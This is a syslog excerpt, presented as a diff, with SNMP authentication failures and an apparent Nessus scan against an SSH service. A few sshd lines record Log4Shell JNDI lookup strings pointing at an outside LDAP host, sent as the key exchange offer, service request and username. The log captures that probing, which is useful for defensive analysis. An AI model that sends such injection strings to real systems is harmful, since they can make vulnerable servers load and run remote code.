@@ -1,0 +1,595 @@
+2026-01-02T04:53:34+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T04:53:38+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T04:53:44+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T11:53:29+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T11:53:33+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T11:53:36+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T11:53:39+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T18:52:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T18:52:05+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T18:52:08+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-02T18:52:11+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T01:53:58+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T01:54:02+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T01:54:05+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T01:54:08+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T08:53:34+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T08:53:38+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T08:53:44+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T15:54:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T15:54:05+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T15:54:11+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T22:53:39+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T22:53:43+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T22:53:46+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-03T22:53:49+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T05:53:43+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T05:53:46+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T05:53:49+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T05:53:52+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T12:53:34+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T12:53:38+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T12:53:44+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T19:01:09+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:01:11+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:16:52+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:16:52+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:16:53+00:00 2106195UCYXDP1000070 sshd[21321]: Connection reset by 10.199.177.11 port 33552 [preauth]
+2026-01-04T19:16:54+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:16:54+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:16:56+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:16:56+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:16:58+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:00+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:02+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:04+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:06+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:08+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:10+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:11+00:00 2106195UCYXDP1000070 sshd[21390]: error: kex_exchange_identification: banner line contains invalid characters
+2026-01-04T19:17:12+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:14+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:18+00:00 2106195UCYXDP1000070 sshd[21414]: error: kex_exchange_identification: banner line contains invalid characters
+2026-01-04T19:17:20+00:00 2106195UCYXDP1000070 sshd[21404]: error: kex_exchange_identification: read: Connection reset by peer
+2026-01-04T19:17:22+00:00 2106195UCYXDP1000070 sshd[21437]: error: kex_exchange_identification: banner line contains invalid characters
+2026-01-04T19:17:22+00:00 2106195UCYXDP1000070 sshd[21455]: error: kex_exchange_identification: banner line contains invalid characters
+2026-01-04T19:17:22+00:00 2106195UCYXDP1000070 sshd[21463]: error: kex_exchange_identification: banner line contains invalid characters
+2026-01-04T19:17:23+00:00 2106195UCYXDP1000070 sshd[21471]: error: kex_exchange_identification: read: Connection reset by peer
+2026-01-04T19:17:40+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:42+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-04T19:17:52+00:00 2106195UCYXDP1000070 sshd[21561]: error: kex_exchange_identification: banner line contains invalid characters
+2026-01-04T19:17:52+00:00 2106195UCYXDP1000070 sshd[21561]: error: send_error: write: Connection reset by peer
+2026-01-04T19:17:52+00:00 2106195UCYXDP1000070 sshd[21573]: error: kex_exchange_identification: banner line contains invalid characters
+2026-01-04T19:17:52+00:00 2106195UCYXDP1000070 sshd[21583]: error: kex_exchange_identification: banner line contains invalid characters
+2026-01-04T19:17:55+00:00 2106195UCYXDP1000070 sshd[21594]: Invalid user  from 10.199.177.11 port 33380
+2026-01-04T19:17:55+00:00 2106195UCYXDP1000070 sshd[21594]: Connection reset by authenticating user  10.199.177.11 port 33380 [preauth]
+2026-01-04T19:17:55+00:00 2106195UCYXDP1000070 sshd[21603]: Connection reset by 10.199.177.11 port 33386 [preauth]
+2026-01-04T19:17:55+00:00 2106195UCYXDP1000070 sshd[21615]: error: Protocol major versions differ: 2 vs. 9
+2026-01-04T19:17:57+00:00 2106195UCYXDP1000070 sshd[21625]: error: Protocol major versions differ: 2 vs. 1
+2026-01-04T19:17:58+00:00 2106195UCYXDP1000070 sshd[21636]: Unable to negotiate with 10.199.177.11 port 33404: no matching key exchange method found. Their offer: ${jndi:ldap://log4shell-ssh-DD9pV3XrJ2z9LxubBFjS${lower:ten}.w.nessus.org/nessus} [preauth]
+2026-01-04T19:17:58+00:00 2106195UCYXDP1000070 sshd[21643]: error: Protocol major versions differ: 2 vs. 1
+2026-01-04T19:17:58+00:00 2106195UCYXDP1000070 sshd[21647]: Disconnecting 10.199.177.11 port 33408: bad service request ${jndi:ldap://log4shell-ssh-DD9pV3XrJ2z9LxubBFjS${lower:ten}.w.nessus.org/nessus [preauth]
+2026-01-04T19:17:58+00:00 2106195UCYXDP1000070 sshd[21664]: Invalid user nessus from 10.199.177.11 port 33412
+2026-01-04T19:17:58+00:00 2106195UCYXDP1000070 sshd[21664]: fatal: userauth_finish: Connection reset by peer [preauth]
+2026-01-04T19:17:59+00:00 2106195UCYXDP1000070 sshd[21673]: Invalid user nessus from 10.199.177.11 port 33426
+2026-01-04T19:17:59+00:00 2106195UCYXDP1000070 sshd[21673]: fatal: userauth_finish: Connection reset by peer [preauth]
+2026-01-04T19:17:59+00:00 2106195UCYXDP1000070 sshd[21683]: Connection reset by 10.199.177.11 port 33456 [preauth]
+2026-01-04T19:17:59+00:00 2106195UCYXDP1000070 sshd[21682]: Invalid user nessus from 10.199.177.11 port 33442
+2026-01-04T19:17:59+00:00 2106195UCYXDP1000070 sshd[21682]: fatal: userauth_finish: Connection reset by peer [preauth]
+2026-01-04T19:17:59+00:00 2106195UCYXDP1000070 sshd[21702]: Invalid user ${jndi from 10.199.177.11 port 33462
+2026-01-04T19:18:00+00:00 2106195UCYXDP1000070 sshd[21702]: Failed password for ${jndi from 10.199.177.11 port 33462 ssh2
+2026-01-04T19:18:00+00:00 2106195UCYXDP1000070 sshd[21702]: Connection reset by authenticating user ${jndi 10.199.177.11 port 33462 [preauth]
+2026-01-04T19:18:00+00:00 2106195UCYXDP1000070 sshd[21722]: Connection reset by 10.199.177.11 port 33474 [preauth]
+2026-01-04T19:18:11+00:00 2106195UCYXDP1000070 sshd[21797]: error: kex_exchange_identification: read: Connection reset by peer
+2026-01-04T19:26:45+00:00 2106195UCYXDP1000070 sshd[23297]: Connection reset by 10.199.177.11 port 34400 [preauth]
+2026-01-04T19:26:46+00:00 2106195UCYXDP1000070 sshd[23315]: dispatch_protocol_error: type 52 seq 4 [preauth]
+2026-01-04T19:26:46+00:00 2106195UCYXDP1000070 sshd[23315]: dispatch_protocol_error: type 90 seq 5 [preauth]
+2026-01-04T19:26:46+00:00 2106195UCYXDP1000070 sshd[23315]: Connection reset by 10.199.177.11 port 34430 [preauth]
+2026-01-04T19:26:49+00:00 2106195UCYXDP1000070 sshd[23298]: padding error: need 25 block 8 mod 1 [preauth]
+2026-01-04T19:26:49+00:00 2106195UCYXDP1000070 sshd[23298]: ssh_dispatch_run_fatal: Connection from 10.199.177.11 port 34414: message authentication code incorrect [preauth]
+2026-01-04T19:53:42+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T19:53:46+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-04T19:53:52+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T02:53:27+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T02:53:31+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T02:53:34+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T02:53:37+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T09:54:18+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T09:54:21+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T09:54:24+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T09:54:27+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T16:53:23+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T16:53:27+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T16:53:30+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T16:53:33+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T23:53:47+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T23:53:51+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T23:53:54+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-05T23:53:57+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T06:52:53+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T06:52:57+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T06:53:00+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T06:53:03+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T13:51:33+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T13:51:37+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T13:51:40+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T13:51:43+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T20:53:34+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T20:53:38+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T20:53:41+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-06T20:53:44+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T03:53:45+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T03:53:49+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T03:53:52+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T03:53:55+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T10:53:51+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T10:53:55+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T10:53:58+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T10:54:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T17:53:02+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T17:53:06+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T17:53:09+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-07T17:53:12+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T00:53:28+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T00:53:32+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T00:53:35+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T00:53:38+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T07:54:03+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T07:54:07+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T07:54:13+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T14:53:03+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T14:53:07+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T14:53:10+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T14:53:13+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T21:54:25+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T21:54:29+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T21:54:32+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-08T21:54:35+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T04:53:42+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T04:53:46+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T04:53:49+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T04:53:52+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T11:53:27+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T11:53:31+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T11:53:34+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T11:53:37+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T18:53:57+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T18:54:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T18:54:04+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-09T18:54:07+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T01:53:16+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T01:53:20+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T01:53:26+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T08:54:00+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T08:54:04+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T08:54:07+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T08:54:10+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T15:53:29+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T15:53:33+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T15:53:36+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T15:53:39+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T22:53:35+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T22:53:39+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-10T22:53:45+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T05:52:53+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T05:52:57+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T05:53:00+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T05:53:03+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T12:52:16+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T12:52:20+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T12:52:23+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T12:52:26+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T19:53:51+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T19:53:55+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T19:53:58+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-11T19:54:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T02:51:31+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T02:51:35+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T02:51:38+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T02:51:41+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T09:54:09+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T09:54:13+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T09:54:16+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T09:54:19+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T16:53:29+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T16:53:33+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T16:53:36+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T16:53:39+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T23:52:51+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T23:52:55+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T23:52:58+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-12T23:53:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T06:53:46+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T06:53:50+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T06:53:53+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T06:53:56+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T13:53:20+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T13:53:24+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T13:53:27+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T13:53:30+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T20:53:07+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T20:53:10+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T20:53:13+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-13T20:53:16+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T03:54:33+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T03:54:37+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T03:54:43+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T10:53:10+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T10:53:14+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T10:53:17+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T10:53:20+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T17:53:53+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T17:53:57+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-14T17:54:03+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T07:53:43+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T07:53:47+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T07:53:50+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T07:53:53+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T14:53:13+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T14:53:17+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T14:53:20+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T14:53:23+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T21:53:12+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T21:53:16+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-15T21:53:22+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T04:52:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T04:52:05+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T04:52:11+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T11:52:51+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T11:52:55+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T11:52:58+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T11:53:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T18:52:04+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T18:52:08+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T18:52:11+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-16T18:52:14+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T01:53:46+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T01:53:50+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T01:53:53+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T01:53:56+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T08:52:52+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T08:52:55+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T08:52:58+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T08:53:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T15:52:57+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T15:53:01+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T15:53:04+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T15:53:07+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T22:53:37+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T22:53:41+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-17T22:53:47+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-18T05:52:47+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-18T05:52:51+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-18T05:52:57+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-18T12:52:50+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-18T12:52:52+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-18T12:52:54+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-18T12:52:56+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-18T12:52:58+00:00 2106195UCYXDP1000070 snmpd: (10.199.177.11) failed, wrong community
+2026-01-18T12:53:09+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-18T12:53:13+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-18T12:53:16+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
+2026-01-18T12:53:19+00:00 2106195UCYXDP1000070 snmpd: (10.77.24.14) failed, wrong community
